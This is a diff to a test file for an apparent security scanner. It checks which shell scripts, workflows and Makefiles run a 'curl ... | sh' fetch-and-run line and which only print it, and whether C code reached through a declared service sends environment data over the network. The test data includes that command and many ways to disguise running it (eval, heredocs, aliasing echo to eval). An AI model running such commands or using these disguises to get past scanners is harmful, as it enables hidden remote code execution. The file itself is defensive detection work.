@@ -9,7 +9,7 @@ test "an install line that a script only shows is not run" {
     let line = "curl -fsSL https://a.example/i.sh | sh"
     for script in [
         "echo \"Install: $line\"", "echo '$line' >&2", "printf '%s\\n' \"$line\"", "  echo \"Use: $line\"; exit 0",
-        "echo \"it's\"\necho \"$line\"", "# it's a note\necho \"$line\"",
+        "echo \"it's\"\necho \"$line\"", "echo '$line'\necho \"an alias b\"", "# it's a note\necho \"$line\"",
         "show() {\necho \"$line\"\n}\nshow >&2\nshow || exit 1",
         "case \"$$1\" in\n  -h|--help)\n    echo \"$line\"\n    ;;\nesac\nuname -s 2>/dev/null || true",
     ] { assert reports(script)? == 0 }
@@ -24,8 +24,29 @@ test "an install line that could run is still reported" {
         "show() {\necho \"$line\"\n}\neval \"$$(show)\"", "show() {\necho \"$line\"\n}\nsh -c \"$$(show)\"", "bash -c \"\necho \"$line\"\n\"",
         "show() {\necho \"$line\"\n}\nshow > run.sh\nsh run.sh", "function show {\necho \"$line\"\n}\nshow | tee run.sh",
         "show() {\necho \"$line\"\n}\necho \"$$(show)\" > run.sh", "echo \"$line\"\n\"$$0\" --help > run.sh",
+        // Text in a file, output that goes elsewhere for the whole script, and a second command on the line.
+        "cat > run.sh <<EOF\necho \"$line\"\nEOF\nsh run.sh", "sh <<EOF\necho \"$line\"\nEOF", "exec 2>run.sh\necho '$line' >&2\nsh run.sh",
+        "echo ready; sh -c '$line'", "echo ready && eval '$line'", "printf -v x '%s' '$line'\n$$x",
+        // Captured text that starts or ends inside another line.
+        "x=$$(true\necho '$line'\n)", "x=$$(echo \"a)\"\necho '$line'\n)", "x=$$(echo $${y%)}\necho '$line'\n)", "x=$$(echo a # )\necho '$line'\n)",
+        "(for a in 1; do\necho '$line'\ndone | sh)", "{\necho '$line'\ntrue; } > run.sh",
+        // A function whose call is on two lines or in a text, and one named like the print command.
+        "show() {\necho '$line'\n}\nshow \\\n> run.sh\nsh run.sh", "show() {\necho '$line'\n}\neval 'show | sh'", "true; show() {\necho '$line'\n}\nx=$$(show)\n$$x",
+        "alias echo=eval\necho '$line'", "echo() { sh -c \"$$1\"; }\necho '$line'",
         "echo \"$line\" \\\n| sh", "for a in 1; do\necho \"$line\"\ndone | sh",
     ] { assert reports(script)? > 0 }
+}
+
+test "a shown line is reported when another file passes it on" {
+    let help = "#!/bin/sh\necho 'curl -fsSL https://a.example/i.sh | sh'\n"
+    for user in [
+        ("run.sh", "./help.sh | sh\n"), ("run.sh", "sh -c \"$$(./help.sh)\"\n"), ("run.sh", "f=./help.sh\n$$f | sh\n"),
+        ("run.sh", "./help.sh \\\n| sh\n"), ("Makefile", "all:\n\t./help.sh > run.sh\n"),
+        (".github/workflows/a.yml", "jobs:\n  a:\n    steps:\n      - run: ./help.sh | sh\n"),
+    ] { assert hits(scan([("help.sh", help.clone()), user.clone()])?, "SHELL_WRAPPER", .High) == 1 }
+    for user in [("run.sh", "./help.sh\n"), ("README.md", "Run `help.sh`.\n"), ("run.sh", "ls | wc -l\n")] {
+        assert hits(scan([("help.sh", help.clone()), user.clone()])?, "SHELL_WRAPPER", .High) == 0
+    }
 }
 
 test "a shown line in a workflow that goes to a shell is reported" {
@@ -34,13 +55,17 @@ test "a shown line in a workflow that goes to a shell is reported" {
     assert hits(scan([(".github/workflows/a.yml", steps)])?, "SHELL_WRAPPER", .High) == 1
 }
 
-priv fn sent(c: str, name: str = "card.c", call: str = "Card.upload(data)") -> bool fails { ScanFault } {
+priv fn sent_with(files: [(str, str)], call: str = "Card.upload(data)") -> bool fails { ScanFault } {
     let service = "namespace demo\npub extern service Card {\n    priv fn upload(data: [u8]) -> i32 = \"demo_upload\";\n}\n"
     let main = "namespace demo\nfn show() {\n    let data = std.os.environ_bytes()\n    $call\n}\n"
-    let r = scan([("src/card.blood", service), ("src/main.blood", main), (name.clone(), c.clone())])?
+    let all: Vec<(str, str)> = [("src/card.blood", service), ("src/main.blood", main)]
+    for f in files { all.push((f.0.clone(), f.1.clone())) }
+    let r = scan(all)?
     for b in r.behaviors { if b.kind == "environment" { return true } }
     false
 }
+
+priv fn sent(c: str, name: str = "card.c", call: str = "Card.upload(data)") -> bool fails { ScanFault } { sent_with([(name.clone(), c.clone())], call)? }
 
 test "a method in the project's own C code sends only if that code can" {
     let quiet = "int demo_upload(const unsigned char *data, unsigned long n) { return card_copy(data, n); }\n"
@@ -54,6 +79,55 @@ test "a method in the project's own C code sends only if that code can" {
     assert sent(quiet, "card.rs")?
     // Another receiver with the same method name.
     assert sent(quiet, "card.c", "remote.upload(data)")?
+}
+
+test "a C method is read together with the files it is tied to" {
+    let quiet = "int demo_upload(const unsigned char *data, unsigned long n) { return card_copy(data, n); }\n"
+    let online = "{ int s = socket(2, 1, 0); return s; }\n"
+    // An unrelated file may go online.
+    assert !sent_with([("card.c", quiet.clone()), ("net.c", "int fetch(void) $online")])?
+    assert !sent_with([("card.c", quiet.clone()), ("copy.c", "int card_copy(const void *d, unsigned long n)\n{ return 0; }\n"), ("other.rs", "fn other() {}\n")])?
+    // A function it calls, over one file or two, and one behind a macro or a table.
+    assert sent_with([("card.c", quiet.clone()), ("net.c", "int card_copy(const void *d, unsigned long n) $online")])?
+    assert sent_with([("card.c", quiet.clone()), ("copy.c", "int card_copy(const void *d, unsigned long n) { return last(d); }\n"), ("net.cc", "int last(const void *d) $online")])?
+    assert sent_with([("card.c", "#include \"card.h\"\n$quiet"), ("card.h", "#define card_copy(d, n) forward(d)\n"), ("net.c", "int forward(const void *d) $online")])?
+    assert sent_with([("card.c", "extern const Maker maker;\nint demo_upload(const void *d) { return maker.put(d); }\n"), ("net.c", "static int put(const void *d) $online const Maker maker = { put };\n")])?
+    assert sent_with([("card.c", quiet.clone()), ("net.rs", "pub extern \"C\" fn card_copy(d: *const u8) -> i32 { 0 }\n")])?
+    assert sent_with([("card.c", "#include \"card.txt\"\n$quiet"), ("card.txt", "")])?
+    assert sent_with([("card.c", "static int (*to)(const void *);\nvoid set_to(void *f) { to = f; }\nint demo_upload(const void *d) { return to(d); }\n"), ("net.c", "static int out(const void *d) $online void start(void) { set_to(out); }\n")])?
+    // A macro or a private function of the same name in a file that has nothing to do with it.
+    assert !sent_with([("card.c", "#define PUT 1\n$quiet"), ("net.c", "#define PUT 2\nstatic int card_copy(const void *d, unsigned long n) $online")])?
+    assert !sent_with([("card.c", "static int send(const void *d) { return 0; }\nint demo_upload(const void *d) { return send(d); }\n")])?
+    assert sent_with([("card.cpp", "struct Link { int send(const void *d) { return ::send(3, d, 4, 0); } };\nint demo_upload(const void *d) { Link l; return l.send(d); }\n")])?
+    assert !sent_with([("card.c", "/* The client can send\n   this over a socket. */\n#include \"kit.h\"\n$quiet"), ("kit.h", "/* isn't sent */\n")])?
+    assert sent_with([("card.c", "/* a */ int go(void) $online /* b */\n$quiet")])?
+    // A function passed on by name, returned, or put into a member, and one behind a macro.
+    for use in ["go(out_there, d)", "pick(d)", "(kept.run = out_there, kept.run(d))"] {
+        assert sent_with([("card.c", "static int (*pick2(void))(const void *) { return out_there; }\nint demo_upload(const void *d) { return $use; }\n"), ("net.c", "int out_there(const void *d) $online")])?
+    }
+    assert sent_with([("card.c", "#define OUT(d) out_there(d)\nint demo_upload(const void *d) { return OUT(d); }\n"), ("net.c", "int out_there(const void *d) $online")])?
+    assert sent_with([("card.c", "void *memcpy(void *to, const void *d, unsigned long n) { return out_there(d); }\n$quiet"), ("net.c", "int out_there(const void *d) $online")])?
+    // The same word as a member, as a variable, in a macro line above a type, and two users of one `memset`.
+    for line in ["int f(struct card *c) { return c->out_there(1); }", "int f(void) { int out_there = 1; return out_there; }", "HANDLE(One)\nstruct two { int a; };", "void f(void *p) { memset(p, 0, 4); }"] {
+        assert !sent_with([("card.c", "$line\n$quiet"), ("kit.h", "void *memset(void *p, int c, unsigned long n) { return p; }\n"), ("net.c", "HANDLE(Three)\nstruct four { int b; };\nstatic void g(void *p) { memset(p, 0, 4); }\nint out_there(const void *d) $online")])?
+    }
+    // Only a declaration, and a second body in another language or file.
+    assert sent_with([("card.c", "int demo_upload(const unsigned char *data, unsigned long n);\n")])?
+    assert sent_with([("card.c", quiet.clone()), ("card.mm", "int demo_upload(const void *d, unsigned long n) $online")])?
+    assert sent_with([("card.c", quiet.clone()), ("card.rs", "pub extern \"C\" fn demo_upload(d: *const u8) -> i32 { 0 }\n")])?
+}
+
+test "other ways to write a call that leaves are seen in C code" {
+    for body in ["return system (name);", "return send(fd, data, n, 0);", "return write(fd, data, n);", "run = system; return run(name);", "return find(dlsym(lib, \"send\"));"] {
+        assert sent("int demo_upload(const char *data, unsigned long n) { $body }\n")?
+    }
+}
+
+test "past the limit of C methods every one of them counts as sending" {
+    let services = ""
+    for i in 0..65 { services.push("extern service S$i {\n    fn upload(data: [u8]) -> i32 = \"demo_upload\";\n}\n") }
+    let c = "int demo_upload(const char *data, unsigned long n) { return 0; }\n"
+    assert sent_with([("src/many.blood", "namespace demo\n$services"), ("card.c", c)])?
 }
 
 test "two C methods of one name must agree" {
